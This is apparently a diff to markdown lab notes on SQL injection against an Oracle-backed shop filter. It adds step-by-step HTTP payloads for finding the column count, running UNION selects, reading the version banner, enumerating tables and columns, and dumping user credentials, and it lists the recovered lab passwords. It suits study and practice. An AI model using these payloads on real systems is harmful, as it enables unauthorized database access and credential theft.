@@ -5,8 +5,11 @@
 ﷽
 
 ## Concept
+## Concept
 
-SQL injection allows interfering with database queries by injecting malicious input. Occurs when user data is concatenated into SQL strings without parameterization. Impact: authentication bypass, data retrieval, data modification, RCE. Prevention: parameterized queries (prepared statements), never concatenate user input, least-privilege DB accounts.
+SQL injection lets you interfere with database queries by injecting input that gets concatenated into SQL strings without parameterization. The database executes what you meant as data as if it were part of the command.
+
+Impact: authentication bypass, data retrieval, data modification, sometimes remote code execution. Prevention: parameterized queries (prepared statements), never concatenate user input into SQL, least-privilege database accounts.
 
 ---
 
@@ -79,7 +82,42 @@ Root cause: Username concatenated without sanitization.
 
 **Screenshots:**
 
-*No screenshots available yet for this section, maybe next time*
+![Open lab](images/03-db-version-oracle/open.png)
+![Injection error](images/03-db-version-oracle/injection-error.png)
+![Order by 1](images/03-db-version-oracle/order-by-1.png)
+![Order by 2](images/03-db-version-oracle/order-by-2.png)
+![Error order by 3](images/03-db-version-oracle/error-order-by-3.png)
+![UNION NULL NULL](images/03-db-version-oracle/union-null-null.png)
+![UNION strings](images/03-db-version-oracle/union-strings.png)
+![UNION version](images/03-db-version-oracle/union-version.png)
+
+**Payloads:**
+
+```http
+# Detect injection
+GET /filter?category=Pets' HTTP/2           # 500 Internal Server Error
+
+# Comment out the rest of the query
+GET /filter?category=Pets'-- HTTP/2         # 200 OK
+
+# Determine column count
+GET /filter?category=Pets' ORDER BY 1--+ HTTP/2   # 200 OK
+GET /filter?category=Pets' ORDER BY 2--+ HTTP/2   # 200 OK
+GET /filter?category=Pets' ORDER BY 3--+ HTTP/2   # 500 Internal Server Error -> 2 columns
+
+# Confirm UNION with NULLs (Oracle requires DUAL)
+GET /filter?category=Pets' UNION SELECT NULL, NULL FROM dual--+ HTTP/2   # 200 OK
+
+# Test string columns
+GET /filter?category=Pets' UNION SELECT 'ABC', 'EFG' FROM dual--+ HTTP/2   # 200 OK
+
+# Retrieve Oracle version banner
+GET /filter?category=Pets' UNION SELECT BANNER, 'EFG' FROM v$version-- HTTP/2   # 200 OK
+```
+
+The final request returns the Oracle banner from `v$version`, including `CORE 11.2.0.2.0 Production`. Second column is a dummy string `'EFG'` to match the two-column UNION.
+
+**Root cause:** The `category` parameter is concatenated directly into a SQL query without parameterization, allowing UNION-based SQL injection. Oracle syntax (`--`, `FROM DUAL`, `v$version`) comments out the original query, matches the two-column result, and reads the data dictionary view.
 
 </details>
 
@@ -187,7 +225,51 @@ Root cause: UNION injection + information_schema enumeration.
 
 **Screenshots:**
 
-*No screenshots available yet for this section, maybe next time*
+![Open lab](images/06-db-contents-oracle/open.png)
+![Injection error](images/06-db-contents-oracle/injection-error.png)
+![Comment bypass](images/06-db-contents-oracle/comment-bypass.png)
+![Order by 1](images/06-db-contents-oracle/order-by-1.png)
+![Order by 2](images/06-db-contents-oracle/order-by-2.png)
+![Error order by 3](images/06-db-contents-oracle/error-order-by-3.png)
+![UNION strings](images/06-db-contents-oracle/union-strings.png)
+![List tables](images/06-db-contents-oracle/list-tables.png)
+![List columns](images/06-db-contents-oracle/list-columns.png)
+![Credentials](images/06-db-contents-oracle/credentials.png)
+
+**Payloads:**
+
+```http
+# Detect injection
+GET /filter?category=Pets' HTTP/2           # 500 Internal Server Error
+
+# Comment out the rest of the query
+GET /filter?category=Pets'-- HTTP/2         # 200 OK
+
+# Determine column count
+GET /filter?category=Pets' ORDER BY 1-- HTTP/2   # 200 OK
+GET /filter?category=Pets' ORDER BY 2-- HTTP/2   # 200 OK
+GET /filter?category=Pets' ORDER BY 3-- HTTP/2   # 500 Internal Server Error -> 2 columns
+
+# Confirm UNION with dummy strings (Oracle requires DUAL)
+GET /filter?category=Pets' UNION SELECT 'alal','aaaa' FROM dual-- HTTP/2   # 200 OK
+
+# List tables
+GET /filter?category=Pets' UNION SELECT table_name,'AAAA' FROM all_tables-- HTTP/2   # 200 OK
+
+# List columns of USERS_BTHBJS
+GET /filter?category=Pets' UNION SELECT 'aaaa',column_name FROM all_tab_columns WHERE table_name='USERS_BTHBJS'-- HTTP/2   # 200 OK
+
+# Extract credentials
+GET /filter?category=Pets' UNION SELECT USERNAME_YKNXVE,PASSWORD_GPWZCD FROM USERS_BTHBJS-- HTTP/2   # 200 OK
+```
+
+Credentials found:
+
+- administrator / 077xu82t35srpefizc21
+- carlos / msyp2apb9kqw03fwqfwe
+- wiener / lhrk8fgd7sna6oppd05q
+
+**Root cause:** The `category` parameter is concatenated directly into a SQL query without parameterization, allowing UNION-based SQL injection. Oracle syntax (`--`, `FROM DUAL`, `all_tables`, `all_tab_columns`) enumerates the schema and dumps user credentials.
 
 </details>
 
